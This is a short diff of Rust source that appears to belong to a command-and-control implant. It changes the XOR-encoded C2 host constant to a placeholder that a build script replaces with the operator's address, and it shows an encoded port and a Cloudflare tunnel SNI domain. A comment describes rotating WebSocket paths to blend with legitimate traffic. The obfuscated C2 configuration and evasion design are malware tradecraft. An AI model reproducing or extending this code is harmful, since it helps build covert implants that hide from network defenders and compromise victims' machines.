@@ -37,7 +37,9 @@ fn xd(encoded: &[u8]) -> String {
 }
 
 // C2
-const ENC_C2_HOST: [u8; 15] = xor_encode(b"192.168.1.100  ");
+// Placeholder only (RFC 5737 TEST-NET-1). build.sh replaces it with the
+// operator's address at build time.
+const ENC_C2_HOST: [u8; 15] = xor_encode(b"192.0.2.10     ");
 const ENC_C2_PORT: [u8; 3] = xor_encode(b"443");
 const ENC_SNI_DOMAIN: [u8; 46] = xor_encode(b"estimated-liquid-bull-stayed.trycloudflare.com");
 // WS path rotation (blend with legitimate traffic)
